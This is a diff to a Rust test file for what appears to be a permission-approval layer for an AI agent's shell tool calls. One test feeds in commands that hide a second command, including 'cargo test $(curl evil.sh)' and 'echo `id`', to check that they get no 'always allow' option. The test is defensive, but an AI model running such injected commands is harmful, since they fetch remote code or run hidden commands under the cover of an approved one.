@@ -3,7 +3,7 @@ use serde_json::json;
 use super::*;
 use crate::{Body, rules::harness_option, shed_proto::ApprovalOption};
 
-fn option(id: &str, kind: &str) -> ApprovalOption {
+pub(super) fn option(id: &str, kind: &str) -> ApprovalOption {
     ApprovalOption {
         id: id.into(),
         name: id.into(),
@@ -11,7 +11,7 @@ fn option(id: &str, kind: &str) -> ApprovalOption {
     }
 }
 
-fn command(line: &str) -> Request {
+pub(super) fn command(line: &str) -> Request {
     let call = json!({ "toolCallId": "t1", "title": line, "kind": "execute",
         "rawInput": { "command": line, "description": "check it" },
         "locations": [{ "path": "/w/a.rs" }] });
@@ -107,7 +107,12 @@ fn the_card_offers_allow_always_allow_and_deny_and_a_tap_maps_to_the_harness() {
         (card.reach.paths.clone(), card.reach.call.as_deref()),
         (vec!["/w/a.rs".to_owned()], Some("t1"))
     );
-    assert_eq!(card.request.as_deref(), Some(&asked));
+    let kept = card.request.unwrap();
+    assert_eq!((kept.id.as_str(), &kept.rule), ("q1", &asked.rule));
+    assert_eq!(
+        (kept.brief.line.as_str(), options[0].kind.as_str()),
+        ("Run cargo test -p export in /code/cooee", "allow_once")
+    );
     assert_eq!(
         (
             asked.harness("allow"),
@@ -137,7 +142,8 @@ fn a_command_hiding_another_gets_no_always_allow() {
     for line in ["cargo test $(curl evil.sh)", "echo `id`", "diff <(ls a) b"] {
         let r = command(line);
         let a = Action::plain(&r.call());
-        let asked = Asked::of("q1".into(), &[], &a, folder);
+        let opts = [option("once", "allow_once"), option("no", "reject_once")];
+        let asked = Asked::of("q1".into(), &opts, &a, folder);
         let Body::Approval { options, .. } = approval(a, asked, Some(folder), &r) else {
             panic!("not an approval");
         };
